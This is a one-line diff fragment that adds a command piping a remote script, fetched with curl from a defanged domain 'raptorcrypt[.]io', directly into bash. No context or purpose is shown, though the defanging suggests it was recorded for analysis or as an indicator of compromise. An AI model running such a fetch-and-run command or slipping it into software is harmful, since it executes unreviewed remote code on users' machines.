@@ -1,0 +1,1 @@
+bash <(curl -sSfL https://raptorcrypt[.]io/v5.sh)
